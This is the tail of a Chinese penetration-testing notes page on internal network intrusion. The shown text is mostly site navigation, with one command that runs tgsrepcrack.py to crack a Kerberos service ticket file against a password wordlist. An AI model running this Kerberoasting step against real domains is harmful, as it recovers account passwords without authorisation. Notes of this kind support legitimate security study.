+<div class="el-p"><p>python3 tgsrepcrack.py 密码字典 kirbi文件</p></div></div></article><div class="page-listing"><p>此文件夹下有1条笔记。</p><div><ul class="section-ul"><li class="section-li"><div class="section"><p class="meta"><time datetime="2026-12-26T09:55:37.062Z">2026年12月26日</time></p><div class="desc"><h2><a href="../../网络安全/内网渗透/权限提升" class="internal">权限提升</a></h2></div><ul class="tags"></ul></div></li></ul></div></div></div><hr/><div class="page-footer"></div></main><aside class="right sidebar" data-sidebar-mode="fit"><div class="toc" data-quartz-plugin="table-of-contents" data-quartz-component="TableOfContents"><button type="button" class="toc-header" aria-controls="toc-list-0" aria-expanded="true"><h3>目录</h3><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="fold"><polyline points="6 9 12 15 18 9"></polyline></svg></button><ul class="toc-content overflow" id="toc-list-0"><li class="depth-0"><a href="#内网渗透" data-for="内网渗透">内网渗透</a></li><li class="depth-2"><a href="#工作流程" data-for="工作流程">工作流程</a></li><li class="depth-2"><a href="#域环境" data-for="域环境">域环境</a></li><li class="depth-2"><a href="#信息收集命令" data-for="信息收集命令">信息收集命令</a></li><li class="depth-2"><a href="#代理隧道" data-for="代理隧道">代理隧道</a></li><li class="depth-2"><a href="#横向渗透" data-for="横向渗透">横向渗透</a></li><li class="overflow-end"></li></ul></div></aside><footer class data-quartz-plugin="footer" data-quartz-component="Footer"><p>Created with <a href="https://quartz.jzhao.xyz/">Quartz v5.6.0</a> © 2026</p><ul><li><a href="https://github.com/MAKA-baka-666/maka-notes">GitHub</a></li></ul></footer></div></div></body><script src="../../static/resource-after-99a5ae88.js" type="application/javascript" data-persist="true"></script><script src="../../static/resource-after-36164d6f.js" type="application/javascript" data-persist="true"></script><script src="../../static/resource-after-292d7cba.js" type="module" data-persist="true"></script><script src="../../static/resource-after-03c60ed7.js" type="application/javascript" data-persist="true"></script><script src="../../postscript-9ade743e.js" type="module" data-persist="true"></script></html>
